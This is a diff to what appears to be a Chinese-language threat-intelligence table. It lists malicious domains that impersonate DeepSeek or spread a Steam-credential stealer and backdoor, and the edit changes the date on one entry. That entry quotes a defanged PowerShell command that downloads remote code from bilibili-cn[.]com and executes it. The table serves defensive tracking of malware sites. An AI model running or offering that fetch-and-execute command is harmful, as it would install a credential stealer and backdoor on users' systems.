@@ -135,7 +135,7 @@
 | 2026/12/29 |         hxxps://deepseekch[.]net          |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1371 |
 | 2026/12/29 |          hxxps://deeepseek[.]org          |  **仿冒 DeepSeek、传播病毒**   |                           同 1367                            |                            无                            | 1372 |
 | 2026/12/29 |      hxxps://deepseek-og[.]com[.]cn       |  **仿冒 DeepSeek、传播病毒**   |         hxxps://yegkjasgjsg[.]club/DeepSeek%20[.]zip         |                            无                            | 1373 |
-| 2026/12/29 |         hxxps://bilibili-cn[.]com         | **传播 Steam 窃密 / 后门木马** | iex ((Invoke-WebRequest 'hxxps://bilibili-cn[.]com/optimizer' -UseBasicParsing).Content) |                            无                            | 1374 |
+| 2026/12/30 |         hxxps://bilibili-cn[.]com         | **传播 Steam 窃密 / 后门木马** | iex ((Invoke-WebRequest 'hxxps://bilibili-cn[.]com/optimizer' -UseBasicParsing).Content) |                            无                            | 1374 |
 |   ——————   |           ————————————————————            |        ———————————————         |                ——————————————————————————————                |                        ——————————                        | ———  |
 
 > [!NOTE]
